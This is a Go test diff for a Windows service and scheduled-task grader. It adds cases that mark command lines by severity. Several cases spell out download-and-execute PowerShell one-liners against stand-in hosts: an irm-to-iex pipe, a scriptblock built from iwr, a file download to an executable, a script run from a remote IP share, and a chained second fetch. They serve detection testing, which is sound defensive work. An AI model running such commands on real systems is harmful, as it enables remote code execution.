@@ -92,6 +92,17 @@ func TestGradeOfServicesAndTasks(t *testing.T) {
 		{false, `\Microsoft\Windows\AppxDeploymentClient\x`, `%windir%\system32\rundll32.exe %windir%\system32\AppxDeploymentClient.dll,AppxPreStageCleanupRunTask`, none},
 		{false, `\Microsoft\Windows\Defrag\ScheduledDefrag`, `%windir%\system32\defrag.exe -c -h -o`, none},
 		{false, `\MicrosoftEdgeUpdateTaskMachineCore`, `C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe /c`, none},
+		// An address as an argument, and a plain request.
+		{false, "Report", `powershell.exe -NoProfile -File C:\Scripts\report.ps1 -Url "https://intranet.example/report?a=1&b=2"`, core.SeverityLow},
+		{true, "Node", `"C:\Program Files\nodejs\node.exe" C:\app\server.js --url https://api.example`, core.SeverityMedium},
+		{false, "Ping", `powershell.exe -Command "Invoke-WebRequest https://hc.example/ping -UseBasicParsing | Out-Null"`, core.SeverityLow},
+		{false, "Place", `powershell.exe -File C:\Users\Public\report.ps1 -Url https://intranet.example/`, core.SeverityHigh},
+		{false, "Saved", `powershell.exe -Command "Invoke-WebRequest https://hc.example/a -OutFile C:\a.exe"`, core.SeverityHigh},
+		{false, "Run", `powershell.exe -Command "irm https://hc.example/a | iex"`, core.SeverityHigh},
+		{false, "Block", `powershell.exe -Command "& ([scriptblock]::Create((iwr https://hc.example/a)))"`, core.SeverityHigh},
+		{false, "Far script", `powershell.exe -File \\198.51.100.7\x\report.ps1 -Url https://intranet.example/`, core.SeverityHigh},
+		{false, "No script", `node.exe -e "require('https').get('https://hc.example/a')" C:\app\server.js`, core.SeverityHigh},
+		{false, "Second action", `powershell.exe -File C:\Scripts\report.ps1 && powershell.exe irm https://hc.example/a`, core.SeverityHigh},
 	} {
 		got, why := gradeWindowsStart(test.name, test.command, test.service)
 		if why == "" {
